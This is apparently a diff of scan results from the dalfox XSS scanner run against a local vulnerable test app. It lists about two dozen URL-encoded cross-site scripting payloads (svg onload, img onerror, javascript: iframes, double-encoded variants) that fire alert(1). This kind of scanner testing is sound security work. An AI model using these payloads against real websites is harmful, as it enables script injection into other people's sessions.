@@ -1,29 +1,26 @@
 : 
-original: 138
-: 25
+original: 32
+: 22
 ==================================================
- #1: http://localhost:7000/xss/dom/domwrite?in=javascript%3Aalert%281%29
- #2: http://localhost:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
- #3: http://localhost:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
- #4: http://localhost:7000/xss/reflect/basic?in=%3Cxmp%3E%3Cp+title%3D%22%3C%2Fxmp%3E%3Csvg%2Fonload%3Dalert%281%29%3E
- #5: http://localhost:7000/xss/reflect/basic?in=%22%3E%3Cscript%2F%22%3Ca%22%2Fsrc%3Ddata%3A%3D%22.%3Ca%2C%5B%5D.some%28confirm%29%3E
- #6: http://localhost:7000/xss/reflect/basic?in=%27%3E%3CsVg%2Fonload%3Dalert%281%29+class%3Ddalfox%3E
- #7: http://localhost:7000/xss/reflect/basic_in_tag?in=%22%3E%3CiFrAme%2Fsrc%3DjaVascRipt%3Aalert%281%29+class%3Ddalfox%3E%3C%2FiFramE%3E
- #8: http://localhost:7000/xss/reflect/doubq1?in=%2522%253E%253C%2564%2533%2522%253C%2522%252F%256F%256E%2563%256C%2569%2563%256B%253D%2522%253E%255B%2563%256F%256E%2566%2569%2572%256D%2560%2560%255D%2522%253C%2522%253E%257A
- #9: http://localhost:7000/xss/reflect/doubq1?in=%2527%2522%253E%253C%2569%256D%2567%252F%2573%2572%2563%252F%256F%256E%2565%2572%2572%256F%2572%253D%252E%2531%257C%2561%256C%2565%2572%2574%2560%2560%2520%2563%256C%2561%2573%2573%253D%2564%2561%256C%2566%256F%2578%253E
- #10: http://localhost:7000/xss/reflect/enc2?in=%27%3Easd
- #11: http://localhost:7000/xss/reflect/enc2?in=%22%3Easd
- #12: http://localhost:7000/xss/reflect/full1?in=%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
- #13: http://localhost:7000/xss/reflect/js4_dq?in=%22%3Easd
- #14: http://localhost:7000/xss/reflect/js6_sq_combo1?in=%22%3Easd
- #15: http://localhost:7000/xss/reflect/js6_sq_combo1?in=%27%3Easd
- #16: http://localhost:7000/xss/reflect/js_script_close?in=%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
- #17: http://localhost:7000/xss/dom/domwrite?in=javascript%3Aalert%281%29
- #18: http://localhost:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
- #19: http://localhost:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
- #20: http://localhost:7000/xss/reflect/basic?in=2change%27%3E%3CsVg%2Fonload%3Dalert%281%29+class%3Ddalfox%3E
- #21: http://localhost:7000/xss/reflect/doubq1?in=change_me2%2527%253E%253C%2573%2576%2567%252F%2563%256C%2561%2573%2573%253D%2527%2564%2561%256C%2566%256F%2578%2527%256F%256E%254C%256F%2561%2564%253D%2561%256C%2565%2572%2574%2528%2531%2529%253E
- #22: http://localhost:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
- #23: http://localhost:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
- #24: http://localhost:7000/xss/reflect/onmouseover_div_unquoted?in=changeme6%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
- #25: http://localhost:7000/xss/reflect/full1?in=change_me%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+ #1: http://localhost:9090/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #2: http://localhost:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #3: http://localhost:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #4: http://localhost:9090/xss/reflect/basic?in=%27%3Easd
+ #5: http://localhost:9090/xss/reflect/basic?in=%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #6: http://localhost:9090/xss/reflect/basic?in=%22%3E%3CSvg%2Fonload%3Dalert%281%29+class%3Ddlafox%3E
+ #7: http://localhost:9090/xss/reflect/basic?in=%3C%2Fscript%3E%3Csvg%3E%3Cscript%2Fclass%3Ddalfox%3Ealert%281%29%3C%2Fscript%3E-%2526apos%3B
+ #8: http://localhost:9090/xss/reflect/basic_in_tag?in=%27%22%3E%3Ciframe+srcdoc%3D%22%3Cinput+onauxclick%3Dalert%281%29%3E%22+class%3Ddalfox%3E%3C%2Fiframe%3E
+ #9: http://localhost:9090/xss/reflect/doubq1?in=%2522%253E%253C%2573%2563%2572%2569%2570%2574%2520%2579%253D%2522%253E%253C%2522%253E%252F%252A%253C%2573%2563%2572%2569%2570%2574%252A%2520%252A%252F%2570%2572%256F%256D%2570%2574%2528%2529%253C%252F%2573%2563%2572%2569%2570%2574
+ #10: http://localhost:9090/xss/reflect/doubq1?in=%2522%253E%253C%2569%2546%2572%2541%256D%2565%252F%2573%2572%2563%253D%256A%2561%2556%2561%2573%2563%2552%2569%2570%2574%253A%2561%256C%2565%2572%2574%2528%2531%2529%253E%253C%252F%2569%2546%2572%2561%256D%2545%253E
+ #11: http://localhost:9090/xss/reflect/doubq1?in=%2522%253E%253C%2561%2520%2568%2572%2565%2566%253D%256A%2561%2576%2561%2573%2526%2523%2539%2539%253B%2572%2569%2570%2574%253A%2561%256C%2565%2572%2574%2528%2531%2529%252F%2563%256C%2561%2573%2573%253D%2564%2561%256C%2566%256F%2578%253E%2563%256C%2569%2563%256B
+ #12: http://localhost:9090/xss/reflect/doubq1?in=%2527%2522%253E%253C%2569%256D%2567%252F%2573%2572%2563%252F%256F%256E%2565%2572%2572%256F%2572%253D%252E%2531%257C%2561%256C%2565%2572%2574%2560%2560%2520%2563%256C%2561%2573%2573%253D%2564%2561%256C%2566%256F%2578%253E
+ #13: http://localhost:9090/xss/reflect/enc2?in=%22%3Easd
+ #14: http://localhost:9090/xss/reflect/enc2?in=%27%3Easd
+ #15: http://localhost:9090/xss/reflect/full1?in=%22%3E%3CiFrAme%2Fsrc%3DjaVascRipt%3Aalert%281%29%3E%3C%2FiFramE%3E
+ #16: http://localhost:9090/xss/reflect/full1?in=%27%3E%3CsVg%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
+ #17: http://localhost:9090/xss/reflect/js4_dq?in=%22%3Easd
+ #18: http://localhost:9090/xss/reflect/js6_sq_combo1?in=%27%3Easd
+ #19: http://localhost:9090/xss/reflect/js6_sq_combo1?in=%22%3Easd
+ #20: http://localhost:9090/xss/reflect/js_script_close?in=%27%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick
+ #21: http://localhost:9090/xss/reflect/js_script_close?in=%27%3Easd
+ #22: http://localhost:9090/xss/reflect/js_script_close?in=%3C%2Fscript%3E%3Csvg%3E%3Cscript%2Fclass%3Ddalfox%3Ealert%281%29%3C%2Fscript%3E-%2526apos%3B
